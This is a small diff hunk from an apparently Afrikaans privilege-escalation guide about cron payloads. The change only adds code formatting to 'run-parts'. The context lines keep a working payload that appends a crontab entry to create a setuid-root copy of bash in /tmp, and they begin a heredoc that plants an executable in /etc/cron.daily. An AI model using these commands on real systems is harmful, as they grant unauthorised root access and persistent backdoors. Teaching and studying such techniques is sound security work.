@@ -119,7 +119,7 @@ Minimale cron-payload-voorbeeld:
 echo '* * * * * root cp /bin/bash /tmp/rootbash && chown root:root /tmp/rootbash && chmod 4777 /tmp/rootbash' >> /etc/crontab
 ```
 
-As jy net binne ’n cron-gids kan skryf wat deur run-parts gebruik word, plaas eerder ’n uitvoerbare lêer daar:
+As jy net binne ’n cron-gids kan skryf wat deur `run-parts` gebruik word, plaas eerder ’n uitvoerbare lêer daar:
 
 ```bash
 cat > /etc/cron.daily/backup <<'EOF'
